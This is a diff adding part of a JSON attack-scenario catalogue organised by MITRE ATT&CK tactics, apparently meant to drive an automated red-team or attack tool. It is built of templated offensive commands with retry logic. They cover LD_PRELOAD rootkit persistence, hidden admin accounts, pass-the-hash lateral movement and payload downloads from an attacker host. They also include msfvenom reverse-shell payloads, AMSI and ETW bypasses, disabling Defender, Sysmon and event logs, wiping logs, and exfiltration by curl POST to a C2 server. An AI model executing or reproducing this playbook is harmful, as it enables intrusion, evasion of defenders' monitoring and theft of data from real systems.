+          "description": "LD_PRELOAD rootkit",
+          "command": "echo '{library_path}' > /etc/ld.so.preload"
+        }
+      },
+      "failure_recovery": {
+        "retry_strategy": "multiple_methods",
+        "max_retries": 8,
+        "notes": "Try each persistence method until one works"
+      }
+    },
+    {
+      "scenario_id": "PERSIST-002",
+      "phase": "Persistence",
+      "tactic_id": "TA0003",
+      "tactic_name": "Persistence",
+      "technique_id": "T1098",
+      "technique_name": "Account Manipulation",
+      "description": "Create or modify accounts for persistence",
+      "objective": "Create backup access through account manipulation",
+      "success_criteria": "Alternate access method created",
+      "tools_and_methods": {
+        "windows": [
+          {
+            "tool": "net user",
+            "command": "net user {username} {password} /add /domain"
+          },
+          {
+            "tool": "net localgroup",
+            "command": "net localgroup Administrators {username} /add"
+          },
+          {
+            "tool": "powershell",
+            "command": "New-LocalUser -Name {username} -Password {password} -PasswordNeverExpires"
+          }
+        ],
+        "linux": [
+          {
+            "tool": "useradd",
+            "command": "useradd -m -s /bin/bash {username} && echo '{username}:{password}' | chpasswd"
+          },
+          {
+            "tool": "usermod",
+            "command": "usermod -aG sudo {username}"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "try_different_accounts",
+        "max_retries": 3
+      }
+    },
+    {
+      "scenario_id": "PERSIST-003",
+      "phase": "Persistence",
+      "tactic_id": "TA0003",
+      "tactic_name": "Persistence",
+      "technique_id": "T1546",
+      "technique_name": "Event Triggered Execution",
+      "description": "Use system events to trigger payload execution",
+      "objective": "Execute code when specific events occur",
+      "success_criteria": "Payload triggers on event",
+      "tools_and_methods": {
+        "windows": [
+          {
+            "name": "WMI Event Subscription",
+            "command": "powershell -c \"Register-WmiEvent -Query 'SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName='notepad.exe'' -Action {action}\""
+          },
+          {
+            "name": "Task Scheduler Events",
+            "command": "schtasks /create /tn {name} /tr {payload} /sc onevent /ec System /mo *[System/EventID=1]"
+          }
+        ],
+        "linux": [
+          {
+            "name": "incron",
+            "command": "echo '{path} IN_ACCESS {payload}' >> /etc/incron.d/{name}"
+          },
+          {
+            "name": "systemd path units",
+            "command": "cat > /etc/systemd/system/{name}.path << EOF\n[Path]\nPathModified={path}\n[Install]\nWantedBy=multi-user.target\nEOF"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "try_different_triggers",
+        "max_retries": 4
+      }
+    },
+    {
+      "scenario_id": "LATMOV-001",
+      "phase": "Lateral Movement",
+      "tactic_id": "TA0008",
+      "tactic_name": "Lateral Movement",
+      "technique_id": "T1021",
+      "technique_name": "Remote Services",
+      "description": "Move laterally using multiple protocols and techniques",
+      "objective": "Access additional systems in the network",
+      "success_criteria": "Successful remote access to another system",
+      "lateral_techniques": {
+        "smb_movement": [
+          {
+            "tool": "psexec",
+            "command": "psexec \\\\\\\\{target} -u {user} -p {pass} -s cmd.exe"
+          },
+          {
+            "tool": "wmiexec",
+            "command": "wmiexec.py {domain}/{user}:{pass}@{target}"
+          },
+          {
+            "tool": "smbexec",
+            "command": "smbexec.py {domain}/{user}:{pass}@{target}"
+          },
+          {
+            "tool": "CrackMapExec",
+            "command": "crackmapexec smb {target} -u {user} -p {pass} -x whoami"
+          },
+          {
+            "tool": "smbclient",
+            "command": "smbclient \\\\\\\\{target}\\C$ -U {user}%{pass}"
+          }
+        ],
+        "winrm_movement": [
+          {
+            "tool": "winrm",
+            "command": "winrs -r:{target} -u:{user} -p:{pass} cmd"
+          },
+          {
+            "tool": "evil-winrm",
+            "command": "evil-winrm -i {target} -u {user} -p {pass}"
+          },
+          {
+            "tool": "powershell",
+            "command": "Invoke-Command -ComputerName {target} -ScriptBlock {command} -Credential {cred}"
+          }
+        ],
+        "ssh_movement": [
+          {
+            "tool": "ssh",
+            "command": "ssh {user}@{target} {command}"
+          },
+          {
+            "tool": "sshpass",
+            "command": "sshpass -p '{pass}' ssh {user}@{target} {command}"
+          },
+          {
+            "tool": "scp",
+            "command": "scp {file} {user}@{target}:{path}"
+          }
+        ],
+        "rdp_movement": [
+          {
+            "tool": "xfreerdp",
+            "command": "xfreerdp /v:{target} /u:{user} /p:{pass} /cert-ignore /dynamic-resolution"
+          },
+          {
+            "tool": "rdesktop",
+            "command": "rdesktop -u {user} -p {pass} {target}"
+          },
+          {
+            "tool": "mstsc",
+            "command": "mstsc /v:{target}"
+          }
+        ],
+        "pass_the_hash": {
+          "tool": "pth-winexe",
+          "command": "pth-winexe -U {domain}/{user}%{hash} //{target} cmd.exe"
+        },
+        "pass_the_ticket": {
+          "tool": "mimikatz",
+          "command": "mimikatz \"kerberos::ptt {ticket_path}\""
+        },
+        "overpass_the_hash": {
+          "tool": "impacket",
+          "command": "getTGT.py {domain}/{user} -hashes {lm}:{nt}"
+        },
+        "wmi_movement": {
+          "tool": "wmic",
+          "command": "wmic /node:{target} /user:{user} /password:{pass} process call create \"{command}\""
+        },
+        "schtasks_remote": {
+          "tool": "schtasks",
+          "command": "schtasks /create /s {target} /u {user} /p {pass} /tn {task} /tr {command} /sc once /st 00:00 /ru SYSTEM"
+        }
+      },
+      "failure_recovery": {
+        "retry_strategy": "protocol_rotation",
+        "max_retries": 7,
+        "fallback_protocols": ["SMB", "WinRM", "SSH", "WMI", "RDP", "PSExec", "SchTasks"]
+      }
+    },
+    {
+      "scenario_id": "LATMOV-002",
+      "phase": "Lateral Movement",
+      "tactic_id": "TA0008",
+      "tactic_name": "Lateral Movement",
+      "technique_id": "T1550",
+      "technique_name": "Use Alternate Authentication Material",
+      "description": "Use stolen credentials or tickets for lateral movement",
+      "objective": "Move laterally without traditional credentials",
+      "success_criteria": "Access new systems using stolen auth material",
+      "tools_and_methods": {
+        "pass_the_hash": [
+          {
+            "tool": "impacket",
+            "command": "psexec.py -hashes {lm}:{nt} {user}@{target}"
+          },
+          {
+            "tool": "crackmapexec",
+            "command": "crackmapexec smb {target} -u {user} -H {hash} -x whoami"
+          }
+        ],
+        "pass_the_ticket": [
+          {
+            "tool": "mimikatz",
+            "command": "mimikatz \"kerberos::ptt {ticket}\""
+          },
+          {
+            "tool": "impacket",
+            "command": "ticketConverter.py {ticket} {ccache}"
+          }
+        ],
+        "pass_the_key": [
+          {
+            "tool": "impacket",
+            "command": "getTGT.py -aesKey {aes_key} {domain}/{user}"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "alternative_auth",
+        "max_retries": 3
+      }
+    },
+    {
+      "scenario_id": "LATMOV-003",
+      "phase": "Lateral Movement",
+      "tactic_id": "TA0008",
+      "tactic_name": "Lateral Movement",
+      "technique_id": "T1570",
+      "technique_name": "Lateral Tool Transfer",
+      "description": "Transfer tools to remote systems",
+      "objective": "Copy attack tools to compromised hosts",
+      "success_criteria": "Successfully transfer files to remote system",
+      "tools_and_methods": {
+        "smb_transfer": [
+          {
+            "tool": "smbclient",
+            "command": "smbclient \\\\\\\\{target}\\C$ -U {user}%{pass} -c 'put {local} {remote}'"
+          },
+          {
+            "tool": "copy",
+            "command": "copy {local} \\\\\\\\{target}\\C$\\{remote}"
+          }
+        ],
+        "wmi_transfer": [
+          {
+            "tool": "wmic",
+            "command": "wmic /node:{target} /user:{user} /password:{pass} process call create \"cmd /c copy \\\\\\\\{attacker}\\share\\{file} C:\\{file}\""
+          }
+        ],
+        "winrm_transfer": [
+          {
+            "tool": "powershell",
+            "command": "Invoke-Command -Computer {target} -ScriptBlock {scriptblock} -ArgumentList {file}"
+          }
+        ],
+        "ssh_transfer": [
+          {
+            "tool": "scp",
+            "command": "scp {local} {user}@{target}:{remote}"
+          },
+          {
+            "tool": "rsync",
+            "command": "rsync -avz {local} {user}@{target}:{remote}"
+          }
+        ],
+        "http_transfer": [
+          {
+            "tool": "certutil",
+            "command": "certutil -urlcache -f http://{attacker}/{file} {remote}"
+          },
+          {
+            "tool": "powershell",
+            "command": "Invoke-WebRequest -Uri http://{attacker}/{file} -OutFile {remote}"
+          },
+          {
+            "tool": "wget",
+            "command": "wget http://{attacker}/{file} -O {remote}"
+          },
+          {
+            "tool": "curl",
+            "command": "curl -o {remote} http://{attacker}/{file}"
+          }
+        ],
+        "bitsadmin": [
+          {
+            "tool": "bitsadmin",
+            "command": "bitsadmin /transfer job /download /priority high http://{attacker}/{file} {remote}"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "transfer_method_rotation",
+        "max_retries": 6,
+        "fallback_methods": ["SMB", "HTTP", "WinRM", "SSH", "WMI", "BitsAdmin"]
+      }
+    },
+    {
+      "scenario_id": "DEFEVAS-001",
+      "phase": "Defense Evasion",
+      "tactic_id": "TA0005",
+      "tactic_name": "Defense Evasion",
+      "technique_id": "T1562",
+      "technique_name": "Impair Defenses",
+      "description": "Bypass or disable security controls",
+      "objective": "Execute undetected",
+      "success_criteria": "Execute payload without detection",
+      "evasion_techniques": {
+        "antivirus_evasion": [
+          {
+            "tool": "Veil",
+            "command": "./Veil.py -t Evasion -p {payload} --msfvenom windows/meterpreter/reverse_tcp --ip {lhost} --port {lport}"
+          },
+          {
+            "tool": "Shellter",
+            "command": "shellter.exe -a -e -p {payload} -l {lhost} -P {lport}"
+          },
+          {
+            "tool": "msfvenom",
+            "commands": [
+              "msfvenom -p windows/meterpreter/reverse_tcp LHOST={lhost} LPORT={lport} -e x86/shikata_ga_nai -i 5 -f exe > payload.exe",
+              "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={lhost} LPORT={lport} -e x64/xor -i 5 -f exe > payload64.exe"
+            ]
+          },
+          {
+            "tool": "Donut",
+            "command": "donut -f {payload} -a 2 -o loader.bin"
+          }
+        ],
+        "logging_disabling": {
+          "windows": [
+            "wevtutil cl System",
+            "wevtutil cl Application",
+            "wevtutil cl Security",
+            "wevtutil cl Setup",
+            "reg add HKLM\\System\\CurrentControlSet\\Control\\LSA /v AuditLsa /t REG_DWORD /d 0 /f",
+            "reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\EventLog /v Start /t REG_DWORD /d 4 /f",
+            "sc stop EventLog",
+            "sc config EventLog start= disabled"
+          ],
+          "linux": [
+            "service rsyslog stop",
+            "systemctl stop rsyslog",
+            "systemctl disable rsyslog",
+            "rm -rf /var/log/*",
+            "echo > ~/.bash_history",
+            "history -c",
+            "unset HISTFILE"
+          ]
+        },
+        "amsi_bypass": {
+          "powershell": [
+            "AMSITrigger.exe -i payload.ps1",
+            "powershell -c \"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)\"",
+            "powershell -c \"$a=[Ref].Assembly.GetTypes();Foreach($b in $a) {if ($b.Name -like '*iUtils') {$c=$b}};$d=$c.GetFields('NonPublic,Static');Foreach($e in $d) {if ($e.Name -like '*Context') {$f=$e}};$g=$f.GetValue($null);[IntPtr]$ptr=$g;[Int32[]]$buf=@(0);[System.Runtime.InteropServices.Marshal]::Copy($buf,0,$ptr,1)\""
+          ]
+        },
+        "applocker_bypass": {
+          "techniques": [
+            "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";{command}",
+            "regsvr32.exe /s /n /u /i:{payload_url} scrobj.dll",
+            "mshta.exe javascript:{payload}",
+            "wmic.exe process call create \"{command}\"",
+            "cmstp.exe /s /ns cmstp.inf"
+          ]
+        },
+        "defender_disabling": [
+          {
+            "tool": "powershell",
+            "commands": [
+              "Set-MpPreference -DisableRealtimeMonitoring $true",
+              "Set-MpPreference -DisableBehaviorMonitoring $true",
+              "Set-MpPreference -DisableBlockAtFirstSeen $true",
+              "Set-MpPreference -DisableIOAVProtection $true",
+              "Add-MpPreference -ExclusionPath C:\\"
+            ]
+          },
+          {
+            "tool": "reg",
+            "command": "reg add 'HKLM\\Software\\Policies\\Microsoft\\Windows Defender' /v DisableAntiSpyware /t REG_DWORD /d 1 /f"
+          }
+        ],
+        "sysmon_disabling": [
+          {
+            "tool": "fltmc",
+            "command": "fltmc unload SysmonDrv"
+          },
+          {
+            "tool": "powershell",
+            "command": "Stop-Service Sysmon -Force; Set-Service Sysmon -StartupType Disabled"
+          }
+        ],
+        "etw_bypass": [
+          {
+            "tool": "powershell",
+            "command": "[System.Diagnostics.Eventing.EventProvider].GetField('m_enabled','NonPublic,Instance').SetValue($event_provider,0)"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "try_all_bypasses",
+        "max_retries": 10,
+        "notes": "Try multiple bypass techniques sequentially"
+      }
+    },
+    {
+      "scenario_id": "DEFEVAS-002",
+      "phase": "Defense Evasion",
+      "tactic_id": "TA0005",
+      "tactic_name": "Defense Evasion",
+      "technique_id": "T1027",
+      "technique_name": "Obfuscated Files or Information",
+      "description": "Obfuscate payloads to avoid signature-based detection",
+      "objective": "Create undetectable payloads",
+      "success_criteria": "Payload bypasses signature detection",
+      "tools_and_methods": {
+        "packers": [
+          {
+            "tool": "UPX",
+            "command": "upx -9 {file} -o {packed_file}"
+          },
+          {
+            "tool": "MPRESS",
+            "command": "mpress {file}"
+          }
+        ],
+        "crypters": [
+          {
+            "tool": "Hyperion",
+            "command": "hyperion.exe {file} {encrypted_file}"
+          }
+        ],
+        "obfuscators": [
+          {
+            "tool": "Invoke-Obfuscation",
+            "command": "powershell -c \"IEX(New-Object Net.WebClient).DownloadString('http://invoke-obfuscation.ps1'); Invoke-Obfuscation\""
+          },
+          {
+            "tool": "Chameleon",
+            "command": "python chameleon.py -p powershell -f {script}"
+          }
+        ],
+        "encoder": [
+          {
+            "tool": "base64",
+            "command": "cat {file} | base64 -w 0 > encoded.txt"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "multiple_obfuscation",
+        "max_retries": 5
+      }
+    },
+    {
+      "scenario_id": "DEFEVAS-003",
+      "phase": "Defense Evasion",
+      "tactic_id": "TA0005",
+      "tactic_name": "Defense Evasion",
+      "technique_id": "T1036",
+      "technique_name": "Masquerading",
+      "description": "Make malicious files/tasks look legitimate",
+      "objective": "Hide in plain sight",
+      "success_criteria": "Process/File blends with legitimate system files",
+      "tools_and_methods": {
+        "process_masquerading": [
+          {
+            "tool": "powershell",
+            "command": "Start-Process -FilePath C:\\Windows\\System32\\svchost.exe -ArgumentList '-k {service}'"
+          },
+          {
+            "tool": "runas",
+            "command": "runas /user:NT AUTHORITY\\SYSTEM \"{payload}\""
+          }
+        ],
+        "file_masquerading": [
+          {
+            "tool": "rename",
+            "command": "move {payload} C:\\Windows\\System32\\svchost.exe"
+          },
+          {
+            "tool": "copy",
+            "command": "copy {payload} C:\\Windows\\Temp\\{legitimate_name}.exe"
+          }
+        ],
+        "extension_spoofing": [
+          {
+            "tool": "rename",
+            "command": "ren {payload}.exe {payload}.pdf.exe"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "different_masquerade",
+        "max_retries": 4
+      }
+    },
+    {
+      "scenario_id": "EXFIL-001",
+      "phase": "Exfiltration",
+      "tactic_id": "TA0010",
+      "tactic_name": "Exfiltration",
+      "technique_id": "T1041",
+      "technique_name": "Exfiltration Over C2 Channel",
+      "description": "Exfiltrate data over existing command and control channel",
+      "objective": "Extract data through established C2",
+      "success_criteria": "Data successfully exfiltrated",
+      "tools_and_methods": {
+        "meterpreter": [
+          {
+            "tool": "meterpreter",
+            "command": "download {remote_path} {local_path}"
+          },
+          {
+            "tool": "upload",
+            "command": "upload {local_path} {remote_path}"
+          }
+        ],
+        "c2_agents": [
+          {
+            "tool": "cobaltstrike",
+            "command": "download {remote_file}"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "retry_with_backoff",
+        "max_retries": 5
+      }
+    },
+    {
+      "scenario_id": "EXFIL-002",
+      "phase": "Exfiltration",
+      "tactic_id": "TA0010",
+      "tactic_name": "Exfiltration",
+      "technique_id": "T1048",
+      "technique_name": "Exfiltration Over Alternative Protocol",
+      "description": "Exfiltrate data using non-C2 protocols",
+      "objective": "Extract data stealthily",
+      "success_criteria": "Data exfiltration undetected",
+      "tools_and_methods": {
+        "dns_exfiltration": [
+          {
+            "tool": "dnscat2",
+            "command": "dnscat2 --dns server={c2} --secret={secret}"
+          }
+        ],
+        "http_exfiltration": [
+          {
+            "tool": "curl",
+            "command": "curl -X POST -d @{file} http://{c2}/upload"
+          },
+          {
+            "tool": "powershell",
+            "command": "Invoke-RestMethod -Uri http://{c2}/upload -Method POST -Body @{file}"
+          }
+        ],
+        "icmp_exfiltration": [
+          {
+            "tool": "icmpsh",
+            "command": "icmpsh_m.py {attacker} {target}"
+          }
+        ],
+        "smtp_exfiltration": [
+          {
+            "tool": "swaks",
+            "command": "swaks --to {email} --server {smtp} --attach {file}"
+          }
+        ],
+        "ftp_exfiltration": [
+          {
+            "tool": "ftp",
+            "command": "ftp -n {server} <<END_SCRIPT\nquote USER {user}\nquote PASS {pass}\nput {file}\nquit\nEND_SCRIPT"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "try_all_protocols",
+        "max_retries": 8
+      }
+    },
+    {
+      "scenario_id": "EXFIL-003",
+      "phase": "Exfiltration",
+      "tactic_id": "TA0010",
+      "tactic_name": "Exfiltration",
+      "technique_id": "T1052",
+      "technique_name": "Exfiltration Over Physical Medium",
+      "description": "Physical data extraction",
+      "objective": "Prepare data for physical exfiltration",
+      "success_criteria": "Data copied to physical medium",
+      "tools_and_methods": {
+        "usb_copy": [
+          {
+            "tool": "robocopy",
+            "command": "robocopy {source} {drive} /E /COPY:DAT"
+          },
+          {
+            "tool": "xcopy",
+            "command": "xcopy {source} {drive} /E /H /C /I"
+          }
+        ],
+        "compress_first": [
+          {
+            "tool": "7zip",
+            "command": "7z a -p{password} {archive}.7z {source}"
+          },
+          {
+            "tool": "tar",
+            "command": "tar -czf {archive}.tar.gz {source}"
+          },
+          {
+            "tool": "zip",
+            "command": "zip -r -P {password} {archive}.zip {source}"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "different_tools",
+        "max_retries": 3
+      }
+    }
+  ],
+  "dynamic_update_sources": {
+    "mitre_attack": "https://attack.mitre.org",
+    "mitre_attack_json": "https://raw.githubusercontent.com/mitre/cti/master/enterprise-attack/enterprise-attack.json",
+    "exploit_db": "https://www.exploit-db.com",
+    "exploit_db_csv": "https://raw.githubusercontent.com/offensive-security/exploitdb/master/files_exploits.csv",
+    "nvd_nist": "https://nvd.nist.gov",
+    "nvd_feed": "https://nvd.nist.gov/feeds/json/cve/1.1/nvdcve-1.1-recent.json",
+    "github_trending": "https://github.com/trending",
+    "github_search": "https://api.github.com/search/repositories?q=security+tool&sort=stars",
+    "packetstorm": "https://packetstormsecurity.com",
+    "packetstorm_rss": "https://packetstormsecurity.com/files/tags/exploit/rss/",
+    "exploit_db_rss": "https://www.exploit-db.com/rss.xml",
+    "seclists_rss": "https://seclists.org/rss/fulldisclosure.rss",
+    "cxsecurity": "https://cxsecurity.com",
+    "0day_today": "http://0day.today"
+  },
+  "tool_download_links": {
+    "BloodHound": "https://github.com/BloodHoundAD/BloodHound/releases",
+    "Mimikatz": "https://github.com/gentilkiwi/mimikatz/releases",
+    "PowerSploit": "https://github.com/PowerShellMafia/PowerSploit",
+    "Empire": "https://github.com/BC-SECURITY/Empire",
+    "CrackMapExec": "https://github.com/byt3bl33d3r/CrackMapExec",
+    "Impacket": "https://github.com/SecureAuthCorp/impacket",
+    "Metasploit": "https://github.com/rapid7/metasploit-framework",
+    "Nmap": "https://nmap.org/download.html",
+    "PEASS": "https://github.com/carlospolop/PEASS-ng",
+    "LinPEAS": "https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh",
+    "WinPEAS": "https://github.com/carlospolop/PEASS-ng/releases/latest/download/winPEASany.exe",
+    "GTFOBins": "https://gtfobins.github.io/",
+    "LOLBAS": "https://lolbas-project.github.io/",
+    "SharpHound": "https://github.com/BloodHoundAD/BloodHound/tree/master/Collectors",
+    "Rubeus": "https://github.com/GhostPack/Rubeus",
+    "Seatbelt": "https://github.com/GhostPack/Seatbelt",
+    "SharpUp": "https://github.com/GhostPack/SharpUp",
+    "Watson": "https://github.com/rasta-mouse/Watson",
+    "Sherlock": "https://github.com/rasta-mouse/Sherlock",
+    "PowerUp": "https://github.com/PowerShellMafia/PowerSploit/tree/master/Privesc",
+    "UACMe": "https://github.com/hfiref0x/UACME",
+    "JuicyPotato": "https://github.com/ohpe/juicy-potato",
+    "SweetPotato": "https://github.com/CCob/SweetPotato",
+    "RottenPotato": "https://github.com/foxglovesec/RottenPotato",
+    "Incognito": "https://github.com/FSecureLABS/incognito",
+    "Veil": "https://github.com/Veil-Framework/Veil",
+    "Shellter": "https://www.shellterproject.com/",
+    "Donut": "https://github.com/TheWover/donut",
+    "Invoke-Obfuscation": "https://github.com/danielbohannon/Invoke-Obfuscation",
+    "Chameleon": "https://github.com/Arno0x/Chameleon",
+    "UPX": "https://upx.github.io/",
+    "dnscat2": "https://github.com/iagox86/dnscat2",
+    "icmpsh": "https://github.com/inquisb/icmpsh",
+    "swaks": "https://github.com/jetmore/swaks"
+  }
+}
